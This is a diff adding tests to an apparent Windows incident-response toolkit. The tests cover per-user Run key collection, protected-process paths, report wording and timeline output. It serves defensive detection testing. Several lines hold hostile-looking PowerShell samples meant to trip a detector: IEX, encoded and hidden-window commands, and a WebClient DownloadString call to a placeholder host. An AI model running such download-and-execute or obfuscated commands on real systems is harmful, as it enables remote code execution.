@@ -78,6 +78,88 @@ try {
     Assert 'deleted backups are scored as critical' ($html -match 'delete backups or switch off recovery')
     Assert 'risk findings are saved' (@(Get-ChildItem $new -Filter 'Risk_Findings_REPORT-IOC-PC_*.json').Count -eq 1)
 
+    # --- Every user: a Run key planted for a SECOND user is found when another account collects ---
+    # The second user's settings are stood in for by a temporary key (loading a real saved file
+    # needs an administrator: Test-ElevatedCollection.ps1 does that).
+    $plant = "HawkTest_" + [guid]::NewGuid().ToString('N').Substring(0, 8)
+    $rk = "HKCU:\Software\$plant\Software\Microsoft\Windows\CurrentVersion\Run"
+    $two = "$tmp\two"; New-Item -ItemType Directory $two | Out-Null
+    try {
+        New-Item $rk -Force | Out-Null
+        Set-ItemProperty $rk 'PlantedEntry' '%APPDATA%\planted\evil.exe' -Type ExpandString
+        $env:DFIR_OUTPUT = $two
+        $cmd = "`$Global:DFIR_UserHives = @([pscustomobject]@{Sid='S-1-5-21-1-2-3-1002';User='second.user';Profile='D:\Profiles\second.user';SignedIn=`$false;Readable=`$true;Reason='';Root='Registry::HKEY_CURRENT_USER\Software\$plant';Classes='';Mounts=@();WorkDir=''},[pscustomobject]@{Sid='S-1-5-21-1-2-3-1003';User='locked.user';Profile='D:\Profiles\locked.user';SignedIn=`$false;Readable=`$false;Reason='administrator rights needed';Root='';Classes='';Mounts=@();WorkDir=''}); & '$(Join-Path $Root 'Scripts\Persistence\Registry_RunKeys.ps1')'"
+        $null = & powershell.exe -NoProfile -ExecutionPolicy Bypass -Command $cmd 2>&1 | Out-String
+        $r = Get-ChildItem $two -Filter 'Registry_RunKeys_*.json' | Where-Object { $_.Name -notlike '*.hash.json' } | Select-Object -First 1
+        $rj = if ($r) { Get-Content $r.FullName -Raw | ConvertFrom-Json }
+        $hit = @($rj.Data | Where-Object { $_.ValueName -eq 'PlantedEntry' })
+        Assert 'autostart entry of a second user is found' ($hit.Count -eq 1 -and $hit[0].User -eq 'second.user')
+        Assert 'its %APPDATA% is the folder of that user, not of the collector' ($hit[0].Command -eq 'D:\Profiles\second.user\AppData\Roaming\planted\evil.exe') "($($hit[0].Command))"
+        Assert 'the time the key last changed is recorded' ([bool]$hit[0].KeyLastChangedUtc -and ([datetime]::UtcNow - ([datetime]$hit[0].KeyLastChangedUtc).ToUniversalTime()).TotalMinutes -lt 10) "($($hit[0].KeyLastChangedUtc))"
+        Assert 'a user that could not be read is named in the evidence' (@($rj.UsersChecked | Where-Object { $_.User -eq 'locked.user' -and -not $_.Checked -and $_.Note }).Count -eq 1)
+    } finally { Remove-Item "HKCU:\Software\$plant" -Recurse -Force -ErrorAction SilentlyContinue; $env:DFIR_OUTPUT = $null }
+
+    # --- Program path of a protected process ---
+    Import-Module (Join-Path $Root 'Scripts\Infrastructure\DFIR_Common.psm1') -Force
+    Assert 'lsass path is found even with LSA protection' ((Get-DfirProcessImage (Get-Process lsass).Id) -eq "$env:SystemRoot\System32\lsass.exe") (Get-DfirProcessImage (Get-Process lsass).Id)
+    Assert 'own path matches, unknown process gives nothing' ((Get-DfirProcessImage $PID) -eq (Get-Process -Id $PID).MainModule.FileName -and -not (Get-DfirProcessImage 999999))
+
+    # --- The tool does not report itself, and ordinary PowerShell is not called suspicious ---
+    Import-Module (Join-Path $Root 'Scripts\Infrastructure\DFIR_Common.psm1') -Force
+    $own = [IO.File]::ReadAllText((Join-Path $Root 'Scripts\EventLogs\PowerShell_EventLog.ps1')).Substring(900, 2500)
+    Assert 'a piece of this toolkit is recognised' (Test-DfirOwnScript $own)
+    Assert 'toolkit text with anything added is not' (-not (Test-DfirOwnScript ($own.Insert(1200, "`nStart-Process x.exe`n"))) -and -not (Test-DfirOwnScript 'Invoke-Expression $x'))
+    $src = [IO.File]::ReadAllText((Join-Path $Root 'Scripts\EventLogs\PowerShell_EventLog.ps1'))
+    $rx = & ([scriptblock]::Create([regex]::Match($src, '(?s)\$SuspiciousPS = .*?\r?\n(?=\$MaxSB)').Value + '; $SuspiciousPS'))
+    $bad = 'IEX $a', 'powershell -enc SQBFAFgAIAAkAGEA', 'powershell -e SQBFAFgAIAAkAGEAIAAkAGIA', 'powershell -ep bypass -w hidden', '(New-Object Net.WebClient).DownloadString("http://files.example")', '[Reflection.Assembly]::Load($b)'
+    $fine = 'Out-File x.txt -Encoding utf8', 'Get-Volume -IncludeHidden', 'Get-ChildItem -ErrorAction Stop', 'if ($a -eq 1) { $hidden = 2 }', 'Get-Content x | Where-Object { $_ -ne 3 }'
+    Assert 'suspicious PowerShell is still marked' (-not @($bad | Where-Object { $_ -notmatch $rx }).Count) (@($bad | Where-Object { $_ -notmatch $rx }) -join ' ; ')
+    Assert 'ordinary PowerShell is not' (-not @($fine | Where-Object { $_ -match $rx }).Count) (@($fine | Where-Object { $_ -match $rx }) -join ' ; ')
+
+    # --- Report: missing evidence, indicators, custody wording; timeline: what a time means ---
+    $sha = 'AB' * 32
+    $few = "$tmp\few"
+    Put $few 'RunningProcesses' @{ ProcessCount = 1; Data = @([ordered]@{ PID = 50; ProcessName = 'upd'; ExecutablePath = 'C:\Users\bo\AppData\Roaming\upd.exe'; SignatureStatus = 'NotSigned'; SHA256 = $sha; StartTime = '2026-12-01T08:00:00Z' }) }
+    Put $few 'NetworkConnections' @{ ConnectionCount = 3; Data = @(
+        [ordered]@{ PID = 50; ProcessName = 'upd'; RemoteAddress = '203.0.113.50'; RemotePort = 443; State = 'Established' }
+        [ordered]@{ PID = 60; ProcessName = 'mail'; RemoteAddress = '10.20.0.5'; RemotePort = 443; State = 'Established' }
+        [ordered]@{ PID = 61; ProcessName = 'browser'; RemoteAddress = '8.8.8.8'; RemotePort = 443; State = 'Established' }) }
+    Put $few 'RegistryRunKeys' @{ EntryCount = 2; Data = @(
+        [ordered]@{ RegistryPath = 'HKU\S-1-5-21-1\Software\Run'; User = 'bo'; ValueName = 'upd'; Command = 'C:\Users\bo\AppData\Roaming\upd.exe'; KeyLastChangedUtc = '2026-12-01T08:00:05Z' }
+        [ordered]@{ RegistryPath = 'HKLM:\Software\Run'; ValueName = 'ok'; Command = 'C:\Program Files\ok.exe' }) }
+    Put $few 'CorrelationFindings' @{ Findings = @(
+        [ordered]@{ RuleId = 'C3'; Title = 'upd.exe is running AND persisted (Run key)'; Severity = 'HIGH'; Confidence = 'High'; Summary = 'user-writable path'; FirstSeenUtc = '2026-12-01T08:00:00Z'; Evidence = @([ordered]@{ Artifact = 'RunningProcesses'; Detail = 'pid 50 c:\users\bo\appdata\roaming\upd.exe' }, [ordered]@{ Artifact = 'Run key'; Detail = 'HKU\S-1-5-21-1\Software\Run\upd -> C:\Users\bo\AppData\Roaming\upd.exe' }) }
+        [ordered]@{ RuleId = 'C5'; Title = '9 failed logons from 198.51.100.23 followed by a SUCCESSFUL logon'; Severity = 'CRITICAL'; Confidence = 'High'; Summary = 'then from 10.20.0.9'; FirstSeenUtc = '2026-12-01T09:00:00Z'; Evidence = @([ordered]@{ Artifact = 'Zone.Identifier'; Detail = 'from https://files.example/upd.exe' }) }) }
+    Put $few 'Logon_Sessions_Deep' @{ LogonCount = 1; FailedLogonCount = 0; BruteForceIPCount = 1; BruteForceIPs = @([ordered]@{ SourceIP = ''; FailCount = 9 }) }
+    Put $few 'LateralMovement' @{ PSExecArtifacts = [ordered]@{ PSEXESVCService = [pscustomobject]@{}; PSEXEPipeExists = $false; PAExecService = [pscustomobject]@{} } }
+    $env:DFIR_OUTPUT = $few
+    $null = Run (Join-Path $Root 'Scripts\Reporting\Generate_IR_Report.ps1')
+    $null = Run (Join-Path $Root 'Scripts\Reporting\Timeline_Builder.ps1')
+    $html = [IO.File]::ReadAllText((Get-ChildItem $few -Recurse -Filter 'IR_Report_*.html' | Select-Object -First 1).FullName)
+    $text = [IO.File]::ReadAllText((Get-ChildItem $few -Recurse -Filter 'IR_Summary_*.txt' | Select-Object -First 1).FullName)
+    $ioc  = @(Import-Csv (Get-ChildItem $few -Recurse -Filter 'IOC_*.csv' | Select-Object -First 1).FullName)
+    $obs  = @(Import-Csv (Get-ChildItem $few -Recurse -Filter 'Observed_*.csv' | Select-Object -First 1).FullName)
+    foreach ($want in '203.0.113.50', '198.51.100.23', 'files.example', $sha) {
+        if ($want -eq '203.0.113.50') { continue }   # not named in a finding here: must be observed only
+        Assert "indicator named in a finding is on the list: $($want.Substring(0, [Math]::Min(20, $want.Length)))" (@($ioc | Where-Object { $_.Value -eq $want -and $_.Reason -and $_.Confidence -and $_.Assessment }).Count -eq 1)
+    }
+    Assert 'no blank, internal or merely observed value on the indicator list' (@($ioc | Where-Object { -not $_.Value -or $_.Value -match '^10\.|^8\.8\.|^203\.' }).Count -eq 0) (($ioc | ForEach-Object Value) -join ', ')
+    Assert 'observed values are kept apart and marked as not assessed' (@($obs | Where-Object { $_.Value -eq '8.8.8.8' -and $_.Assessment -eq 'Not assessed' }).Count -eq 1)
+    Assert 'missing evidence reads "Not collected", never 0 or a good setting' ($text -match 'Windows Services\s+: Not collected' -and $text -match 'UAC\s+: Not collected' -and $text -match 'WDigest\s+: Not collected' -and $text -match 'Patches\s+: Not collected' -and $html -notmatch 'Disabled \(Secure\)' -and $html -notmatch "badge-green'>0")
+    Assert 'no made-up LSASS finding when the setting was not read' ($html -notmatch 'LSASS not running as Protected')
+    Assert 'posture is not graded without the settings behind it' ($text -match 'SECURITY POSTURE: NOT ASSESSED' -and $html -notmatch '>(GOOD|STRONG)')
+    $at = { param($s) $html.IndexOf($s) }
+    Assert 'the report opens with what happened, in order, and what to do' ((& $at 'What Happened</h2>') -gt 0 -and (& $at 'What Happened</h2>') -lt (& $at 'In order of time (UTC)') -and (& $at 'In order of time (UTC)') -lt (& $at 'What to do next') -and (& $at 'What to do next') -lt (& $at 'What is not known') -and (& $at 'What is not known') -lt (& $at 'Key Figures</h2>'))
+    Assert 'the time order starts with the earliest finding' ($html -match '(?s)In order of time.{0,400}2026-12-01 08:00')
+    Assert 'coverage stands beside the verdict' ($html -match 'Evidence Coverage' -and $text -match 'COVERAGE\s+: Based on')
+    Assert 'custody text claims no more than the tool can know' (($html + $text) -notmatch '(?i)forensically sound|certify|court-ready|Standards Applied' -and $html -match 'Collected by' -and $html -match 'What the collection itself changes')
+    $tl = @(Import-Csv (Get-ChildItem $few -Recurse -Filter 'Timeline_*.csv' | Select-Object -First 1).FullName)
+    $u = @($tl | Where-Object { $_.Source -eq 'RegistryRunKeys' -and $_.Description -match 'upd' })[0]; $k = @($tl | Where-Object { $_.Source -eq 'RegistryRunKeys' -and $_.Description -match 'ok\.exe' })[0]
+    Assert 'run key: real change time, meaning of the time, severity of the finding, owner' ($u.DateTimeUTC -eq '2026-12-01 08:00:05' -and $u.TimeType -eq 'Key last changed' -and $u.Severity -eq 'HIGH' -and $u.User -eq 'bo') "($($u.DateTimeUTC) $($u.TimeType) $($u.Severity))"
+    Assert 'an empty PsExec check is not an event' (-not @($tl | Where-Object { $_.Source -eq 'PSExec' }).Count)
+    Assert 'no own time: marked as seen at collection' ($k.TimeType -eq 'Seen at collection' -and $k.Severity -eq 'INFO') "($($k.TimeType) $($k.Severity))"
+    $env:DFIR_OUTPUT = $null
+
     # Every field the report and timeline read must be written by the collector of that artifact.
     # A wrong name gives no error, only missing evidence.
     $made = @{}
